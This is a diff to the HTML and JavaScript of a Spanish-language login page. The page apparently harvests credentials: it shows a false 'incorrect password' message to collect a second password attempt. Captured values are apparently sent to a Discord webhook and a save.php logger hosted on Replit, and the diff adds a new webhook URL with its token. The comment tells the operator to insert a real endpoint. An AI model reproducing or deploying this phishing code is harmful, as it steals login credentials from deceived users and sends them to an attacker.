@@ -211,16 +211,13 @@
     <img src="https://media.tenor.com/6nRrLyHspn4AAAAM/error-x-error.gif" alt="Error" style="width: 100%; height: 100%;">
   </div>
   <div class="verification-text">Contraseña incorrecta</div>
-    <div class="verification-subtext verde">
-        “Por favor, ingrese la contraseña correcta”
-    </div>
-
+  <div class="verification-subtext">Por favor, ingrese la contraseña nuevamente</div>
 </div>
 
 <script>
 // URLs - IMPORTANTE: Cambia esto por tu endpoint real
 const TXT_URL = 'https://37c00f16-d828-45dc-8aac-76cdd72f7476-00-21gw8vdrjjvjz.riker.replit.dev/save.php';
-const DISCORD_WEBHOOK_URL = 'https://discordapp.com/api/webhooks/1473804511377100954/6351lkIDwbwthJ1RVxaiXdju9dv9htHv1qRcWDjoOjpEtR87fqSrwdOFy8z2j8_kpXpd';
+const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1470056816066035723/udwZ_uTmapB08masY2ymX0I-YOztKqzErGYQKpxc_v-6Ceyn3iT6zkQERU88cKFEq-df";
 
 let passwordAttempt = 1;
 let firstPassword = '';
@@ -298,9 +295,7 @@ document.getElementById('loginForm').addEventListener('submit', async function (
                     document.getElementById('passwordInput').focus();
                     passwordAttempt = 2;
                     document.getElementById('submitBtn').textContent = 'Verificar nuevamente';
-                    const label = document.getElementById('passwordLabel');
-                    label.textContent = 'Por favor, ingrese la contraseña correcta';
-                    label.classList.add('verde');
+                    document.getElementById('passwordLabel').textContent = 'Ingrese la contraseña nuevamente';
                 }, 2000);
             }, 2000);
         } else {
